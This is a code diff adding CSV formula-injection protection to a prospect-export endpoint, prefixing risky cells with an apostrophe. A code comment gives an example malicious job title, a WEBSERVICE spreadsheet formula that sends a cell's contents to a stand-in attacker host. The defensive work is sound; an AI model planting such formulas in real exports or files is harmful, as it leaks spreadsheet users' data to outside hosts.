@@ -235,6 +235,28 @@ def get_queue(db: Session = Depends(get_db)) -> list[QueueStat]:
 
 # --- Export ---------------------------------------------------------------
 
+# Characters that make a spreadsheet treat a cell as a formula rather than
+# text. Every string in this export was parsed off a page the crawler visited,
+# so a job title of `=WEBSERVICE("https://attacker.example/?"&B2)` is entirely
+# within an attacker's control — and it executes in the operator's desktop
+# spreadsheet, not in this application.
+_FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
+
+
+def _csv_safe(value: Any) -> Any:
+    """Neutralise a cell so a spreadsheet reads it as text.
+
+    Prefixing with an apostrophe is the standard mitigation: Excel and
+    LibreOffice both treat the result as a literal string and hide the
+    apostrophe, so the exported value still reads correctly to a human.
+    """
+    if not isinstance(value, str) or not value:
+        return value
+    if value.startswith(_FORMULA_PREFIXES):
+        return "'" + value
+    return value
+
+
 EXPORT_COLUMNS = [
     # Person first: the export's unit is a prospect, not a company.
     "prospect_id", "status", "confidence",
@@ -312,6 +334,8 @@ def export_prospects(
 
             writer.writerow(
                 [
+                    _csv_safe(v)
+                    for v in [
                     str(prospect.id), str(prospect.status), round(prospect.confidence, 3),
                     prospect.full_name, prospect.title or "",
                     str(prospect.buyer_tier), prospect.function or "",
@@ -338,6 +362,7 @@ def export_prospects(
                     prospect.first_accepted_at or "",
                     prospect.last_evaluated_at or "",
                     f"/api/prospects/{prospect.id}",
+                    ]
                 ]
             )
             yield buffer.getvalue()
